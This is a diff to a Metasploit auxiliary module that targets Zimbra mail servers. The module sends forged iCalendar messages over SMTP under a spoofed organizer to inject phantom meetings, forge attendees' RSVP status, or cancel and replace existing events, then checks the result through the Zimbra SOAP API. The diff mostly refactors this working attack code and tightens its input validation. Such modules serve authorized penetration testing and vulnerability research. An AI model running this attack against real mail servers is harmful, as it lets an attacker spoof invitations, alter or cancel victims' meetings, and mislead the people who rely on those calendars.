@@ -3,7 +3,7 @@
 # Current source: https://github.com/rapid7/metasploit-framework
 ##
 
-require 'msf/core/exploit/remote/http/zimbra/calendar'
+require 'msf/core/exploit/remote/http/zimbra/calendar/event'
 require 'msf/core/exploit/remote/http/zimbra/calendar/soap'
 require 'msf/core/exploit/remote/http/zimbra/smtp'
 
@@ -11,17 +11,15 @@ class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::HTTP::Zimbra
   include Msf::Exploit::Remote::SMTPDeliver
   include Msf::Exploit::Remote::HTTP::Zimbra::Smtp
-  include Msf::Exploit::Remote::HTTP::Zimbra::Calendar
+  include Msf::Exploit::Remote::HTTP::Zimbra::Calendar::Event
   include Msf::Exploit::Remote::HTTP::Zimbra::Calendar::Soap
   include Msf::Exploit::Retry
   include Msf::Auxiliary::Report
   prepend Msf::Exploit::Remote::AutoCheck
 
-  # Input-policy bounds; these are not claims about SMTP's protocol limits.
   MAX_ADDRESS_BYTES = 320
-  MAX_TEXT_BYTES = 512
-  MAX_SEQUENCE = 2_147_483_647
-  MAX_REMINDER_MINUTES = 525_600
+  # RFC 5545 INTEGER and Zimbra DurationInfo use signed 32-bit values.
+  MAX_ICAL_INTEGER = 2_147_483_647
 
   # Zimbra uses a reserved folder ID for Trash, independent of the localized folder name.
   # https://github.com/Zimbra/zm-mailbox/blob/develop/common/src/java/com/zimbra/common/mailbox/FolderConstants.java
@@ -58,7 +56,7 @@ class MetasploitModule < Msf::Auxiliary
           Calendar state. Cancellation and RSVP changes are reported as observations
           because they cannot be attributed to the submitted message from state alone.
           The module was tested on
-          Zimbra 10.1.16, 10.1.21, and 10.1.22. The introduced and fixed releases
+          Zimbra 10.1.16, 10.1.21, 10.1.22, and 10.1.23. The introduced and fixed releases
           are unknown.
         },
         'Author' => [
@@ -99,9 +97,9 @@ class MetasploitModule < Msf::Auxiliary
       [
         OptString.new('ORGANIZER', [true, 'Organizer address claimed in the iCalendar component']),
         OptString.new('UID', [false, 'Existing UID for RSVP/CANCEL/REQUEST; a PHANTOM UID is generated when empty']),
-        OptString.new('ATTENDEE', [false, 'Attendee address whose status RSVP_FORGE changes']),
-        OptEnum.new('PARTSTAT', [false, 'Participation status for RSVP_FORGE', 'DECLINED', PARTSTAT_CODES.keys]),
-        OptEnum.new('ICAL_METHOD', [false, 'Existing-item operation for CANCEL_MODIFY', 'CANCEL', %w[CANCEL REQUEST]]),
+        OptString.new('ATTENDEE', [false, 'Attendee address whose status RSVP_FORGE changes'], conditions: %w[ACTION == RSVP_FORGE]),
+        OptEnum.new('PARTSTAT', [false, 'Participation status for RSVP_FORGE', 'DECLINED', PARTSTAT_CODES.keys], conditions: %w[ACTION == RSVP_FORGE]),
+        OptEnum.new('ICAL_METHOD', [false, 'Existing-item operation for CANCEL_MODIFY', 'CANCEL', %w[CANCEL REQUEST]], conditions: %w[ACTION == CANCEL_MODIFY]),
         OptString.new('START_TIME', [false, 'Replacement start as YYYYMMDDTHHMMSSZ; generated when empty']),
         OptString.new('END_TIME', [false, 'Replacement end as YYYYMMDDTHHMMSSZ; generated when empty']),
         OptString.new('LOCATION', [false, 'Attacker-selected meeting location', '']),
@@ -115,8 +113,15 @@ class MetasploitModule < Msf::Auxiliary
         OptInt.new('VERIFY_TIMEOUT', [true, 'Seconds to wait for the verified Calendar result', 30])
       ]
     )
-    # SMTPDeliver registers a single OptAddress RHOST for the chosen relay.
-    deregister_options('RHOSTS')
+  end
+
+  def validate
+    targets = Msf::RhostsWalker.new(datastore['RHOSTS'], datastore)
+    if targets.to_enum.take(2).length > 1
+      raise Msf::OptionValidateError, { 'RHOSTS' => 'Specify exactly one Zimbra server.' }
+    end
+
+    super
   end
 
   def check
@@ -185,19 +190,16 @@ class MetasploitModule < Msf::Auxiliary
 
   def option_error
     %w[MAILFROM MAILTO ORGANIZER SUBJECT].each do |option|
-      reason = single_line_error(datastore[option], option, option == 'SUBJECT' ? MAX_TEXT_BYTES : MAX_ADDRESS_BYTES)
+      reason = single_line_error(datastore[option], option, option == 'SUBJECT' ? nil : MAX_ADDRESS_BYTES)
       return reason if reason
     end
     %w[LOCATION DESCRIPTION].each do |option|
-      reason = single_line_error(datastore[option], option, MAX_TEXT_BYTES, allow_empty: true)
+      reason = single_line_error(datastore[option], option, allow_empty: true)
       return reason if reason
     end
 
-    if %w[RSVP_FORGE CANCEL_MODIFY].include?(action.name)
-      reason = single_line_error(datastore['UID'], 'UID', MAX_TEXT_BYTES)
-      return reason if reason
-    elsif datastore['UID'].present?
-      reason = single_line_error(datastore['UID'], 'UID', MAX_TEXT_BYTES)
+    if action.name != 'PHANTOM_INJECT' || !datastore['UID'].to_s.empty?
+      reason = single_line_error(datastore['UID'], 'UID')
       return reason if reason
     end
 
@@ -209,8 +211,8 @@ class MetasploitModule < Msf::Auxiliary
       return 'MAILFROM must differ from ORGANIZER to exercise the sender-validation failure'
     end
 
-    return "SEQUENCE must be between 0 and #{MAX_SEQUENCE}" unless datastore['SEQUENCE'].between?(0, MAX_SEQUENCE)
-    return "REMINDER_MINUTES must be between 0 and #{MAX_REMINDER_MINUTES}" unless datastore['REMINDER_MINUTES'].between?(0, MAX_REMINDER_MINUTES)
+    return "SEQUENCE must be between 0 and #{MAX_ICAL_INTEGER}" unless datastore['SEQUENCE'].between?(0, MAX_ICAL_INTEGER)
+    return "REMINDER_MINUTES must be between 0 and #{MAX_ICAL_INTEGER}" unless datastore['REMINDER_MINUTES'].between?(0, MAX_ICAL_INTEGER)
     return 'VERIFY_TIMEOUT must be between 1 and 120' unless datastore['VERIFY_TIMEOUT'].between?(1, 120)
 
     start_time = datastore['START_TIME']
@@ -218,12 +220,18 @@ class MetasploitModule < Msf::Auxiliary
     return 'START_TIME and END_TIME must be supplied together' if start_time.present? != end_time.present?
 
     if start_time.present?
-      return 'START_TIME must use YYYYMMDDTHHMMSSZ' unless parse_timestamp(start_time)
-      return 'END_TIME must use YYYYMMDDTHHMMSSZ' unless parse_timestamp(end_time)
-      return 'END_TIME must be later than START_TIME' unless parse_timestamp(end_time) > parse_timestamp(start_time)
+      starts_at = zimbra_ical_timestamp(start_time)
+      return 'START_TIME must use YYYYMMDDTHHMMSSZ' unless starts_at
+
+      ends_at = zimbra_ical_timestamp(end_time)
+      return 'END_TIME must use YYYYMMDDTHHMMSSZ' unless ends_at
+      return 'END_TIME must be later than START_TIME' unless ends_at > starts_at
     end
 
     return 'VERIFY_USERNAME and VERIFY_PASSWORD must be supplied together' if verification_partial?
+    if action.name == 'CANCEL_MODIFY' && datastore['ICAL_METHOD'] == 'REQUEST' && !verification_configured?
+      return 'Replacing an event requires VERIFY_USERNAME and VERIFY_PASSWORD to check its recurrence and folder'
+    end
 
     if verification_configured?
       reason = zimbra_login_name_error(datastore['VERIFY_USERNAME'], 'VERIFY_USERNAME')
@@ -234,7 +242,8 @@ class MetasploitModule < Msf::Auxiliary
     nil
   end
 
-  def single_line_error(value, name, maximum, allow_empty: false)
+  def single_line_error(value, name, maximum = nil, allow_empty: false)
+    return 'UID must not have leading or trailing whitespace' if name == 'UID' && value.is_a?(String) && value != value.strip
     return "#{name} must not be empty" if value.blank? && !allow_empty
     return if value.blank? && allow_empty
 
@@ -251,22 +260,13 @@ class MetasploitModule < Msf::Auxiliary
     if %w[MAILFROM MAILTO].include?(name) && (!value.ascii_only? || value != datastore[name])
       return "#{name} must be an ASCII SMTP address"
     end
-    return "#{name} must contain at most #{maximum} bytes" if value.bytesize > maximum
+    return "#{name} must contain at most #{maximum} bytes" if maximum && value.bytesize > maximum
 
     nil
   end
 
   def same_address?(first, second)
     zimbra_xml_string(datastore[first]).casecmp?(zimbra_xml_string(datastore[second]))
-  end
-
-  def parse_timestamp(value)
-    return unless value.is_a?(String) && value.match?(/\A\d{8}T\d{6}Z\z/)
-
-    parsed = Time.strptime(value, '%Y%m%dT%H%M%S%z').utc
-    parsed if parsed.strftime('%Y%m%dT%H%M%SZ') == value
-  rescue ArgumentError
-    nil
   end
 
   def action_context
@@ -294,6 +294,7 @@ class MetasploitModule < Msf::Auxiliary
       location: zimbra_xml_string(datastore['LOCATION'].to_s),
       description: zimbra_xml_string(datastore['DESCRIPTION'].to_s),
       reminder: datastore['REMINDER_MINUTES'],
+      partstat: datastore['PARTSTAT'],
       sequence: action.name == 'PHANTOM_INJECT' ? 0 : datastore['SEQUENCE'],
       start_time: start_time,
       end_time: end_time
@@ -304,7 +305,7 @@ class MetasploitModule < Msf::Auxiliary
     print_status("Delivering forged #{context[:method]} for UID #{context[:uid]} to #{context[:recipient]}")
     print_status("RFC and envelope sender: #{context[:sender]}")
     print_status("Claimed organizer: #{context[:organizer]}")
-    print_status("Forged attendee: #{context[:attendee]} -> #{datastore['PARTSTAT']}") if context[:action] == 'RSVP_FORGE'
+    print_status("Forged attendee: #{context[:attendee]} -> #{context[:partstat]}") if context[:action] == 'RSVP_FORGE'
   end
 
   def build_message(context)
@@ -318,7 +319,7 @@ class MetasploitModule < Msf::Auxiliary
       'text/plain; charset="utf-8"', 'base64', 'inline'
     )
     message.add_part(
-      Rex::Text.encode_base64(calendar_body(context), "\r\n"),
+      Rex::Text.encode_base64(zimbra_ical_event(context), "\r\n"),
       "text/calendar; method=\"#{context[:method]}\"; charset=\"utf-8\"", 'base64', nil
     )
     message
@@ -342,46 +343,8 @@ class MetasploitModule < Msf::Auxiliary
     end
   end
 
-  def calendar_body(context)
-    fields = [
-      'BEGIN:VCALENDAR',
-      'VERSION:2.0',
-      "PRODID:-//#{zimbra_ical_text(Faker::App.name)}//#{Faker::App.version}//EN",
-      "METHOD:#{context[:method]}",
-      'BEGIN:VEVENT',
-      "ORGANIZER:mailto:#{context[:organizer]}",
-      attendee_field(context),
-      "UID:#{zimbra_ical_text(context[:uid])}",
-      "DTSTAMP:#{Time.now.utc.strftime('%Y%m%dT%H%M%SZ')}",
-      "SEQUENCE:#{context[:sequence]}",
-      "SUMMARY:#{zimbra_ical_text(context[:subject])}",
-      "DTSTART:#{context[:start_time]}",
-      "DTEND:#{context[:end_time]}"
-    ]
-    fields << "LOCATION:#{zimbra_ical_text(context[:location])}" if context[:location].present? || modifies_existing?(context)
-    fields << "DESCRIPTION:#{zimbra_ical_text(context[:description])}" if context[:description].present? || modifies_existing?(context)
-    fields << (context[:method] == 'CANCEL' ? 'STATUS:CANCELLED' : 'STATUS:CONFIRMED')
-    fields.concat(alarm_fields(context))
-    fields.concat(['END:VEVENT', 'END:VCALENDAR', ''])
-    fields.map { |field| zimbra_ical_fold(field) }.join("\r\n")
-  end
-
-  def attendee_field(context)
-    if context[:action] == 'RSVP_FORGE'
-      "ATTENDEE;PARTSTAT=#{datastore['PARTSTAT']}:mailto:#{context[:attendee]}"
-    else
-      "ATTENDEE;ROLE=REQ-PARTICIPANT;PARTSTAT=NEEDS-ACTION;RSVP=TRUE:mailto:#{context[:attendee]}"
-    end
-  end
-
   def modifies_existing?(context)
     context[:action] == 'CANCEL_MODIFY' && context[:method] == 'REQUEST'
-  end
-
-  def alarm_fields(context)
-    return [] unless context[:action] == 'PHANTOM_INJECT' && context[:reminder].positive?
-
-    ['BEGIN:VALARM', "TRIGGER:-PT#{context[:reminder]}M", 'ACTION:DISPLAY', 'DESCRIPTION:Meeting reminder', 'END:VALARM']
   end
 
   def deliver!(context)
@@ -415,15 +378,7 @@ class MetasploitModule < Msf::Auxiliary
   rescue Rex::ConnectionError => e
     { status: :unreachable, reason: e.message }
   ensure
-    begin
-      disconnect if connected?
-    rescue IOError, Rex::SocketError, Errno::ECONNRESET, Errno::EPIPE => e
-      vprint_status("SMTP connection closed before QUIT completed: #{e.message}")
-    ensure
-      # SMTPDeliver sends QUIT before releasing its socket and connection flag.
-      Msf::Exploit::Remote::Tcp.instance_method(:disconnect).bind_call(self) if sock
-      @connected = false
-    end
+    zimbra_smtp_close
   end
 
   def check_code_for_smtp(result)
@@ -477,6 +432,12 @@ class MetasploitModule < Msf::Auxiliary
       before = zimbra_appointment(login[:token], context[:uid])
       return before unless before[:status] == :success
 
+      folders = zimbra_calendar_folder_ancestors(login[:token], before[:appointment][:folder])
+      return folders unless folders[:status] == :success
+      if folders[:ids].include?(TRASH_FOLDER_ID)
+        return { status: :bad_config, reason: 'The existing event or its calendar is in Trash' }
+      end
+
       reason = existing_event_error(context, before[:appointment])
       return { status: :bad_config, reason: reason } if reason
     end
@@ -486,6 +447,9 @@ class MetasploitModule < Msf::Auxiliary
 
   def existing_event_error(context, appointment)
     return 'The existing event is already in Trash' if appointment[:folder] == TRASH_FOLDER_ID
+    if modifies_existing?(context) && appointment[:recurring] != false
+      return 'Replacing a recurring event is unsupported because the recurrence schedule would be lost'
+    end
     unless appointment[:organizer]&.casecmp?(context[:organizer])
       return "The existing event organizer is #{appointment[:organizer] || 'missing'}"
     end
@@ -494,7 +458,7 @@ class MetasploitModule < Msf::Auxiliary
     if context[:action] == 'RSVP_FORGE'
       current = appointment[:attendees][context[:attendee].downcase]
       return 'ATTENDEE is not present on the existing organizer event' unless current
-      return "ATTENDEE already has #{datastore['PARTSTAT']} status" if current == PARTSTAT_CODES[datastore['PARTSTAT']]
+      return "ATTENDEE already has #{context[:partstat]} status" if current == PARTSTAT_CODES[context[:partstat]]
     elsif !appointment[:attendees].key?(context[:recipient].downcase)
       return 'MAILTO is not present as an attendee on the existing event'
     end
@@ -528,8 +492,8 @@ class MetasploitModule < Msf::Auxiliary
       verify_phantom(context, appointment)
     when 'RSVP_FORGE'
       current = appointment[:attendees][context[:attendee].downcase]
-      if current == PARTSTAT_CODES[datastore['PARTSTAT']]
-        { status: :observed, reason: "Observed #{context[:attendee]}'s #{datastore['PARTSTAT']} status in #{context[:organizer]}'s event" }
+      if current == PARTSTAT_CODES[context[:partstat]]
+        { status: :observed, reason: "Observed #{context[:attendee]}'s #{context[:partstat]} status in #{context[:organizer]}'s event" }
       else
         { status: :unchanged, reason: "Attendee status is #{current || 'missing'}" }
       end
@@ -622,14 +586,9 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def check_code_for_verification(result)
-    case result[:status]
-    when :auth_failed
-      Msf::Exploit::CheckCode::Unknown(result[:reason])
-    when :not_vulnerable
-      Msf::Exploit::CheckCode::Safe(result[:reason])
-    else
-      Msf::Exploit::CheckCode::Unknown(result[:reason])
-    end
+    return Msf::Exploit::CheckCode::Safe(result[:reason]) if result[:status] == :not_vulnerable
+
+    Msf::Exploit::CheckCode::Unknown(result[:reason])
   end
 
   def version_suffix(version)
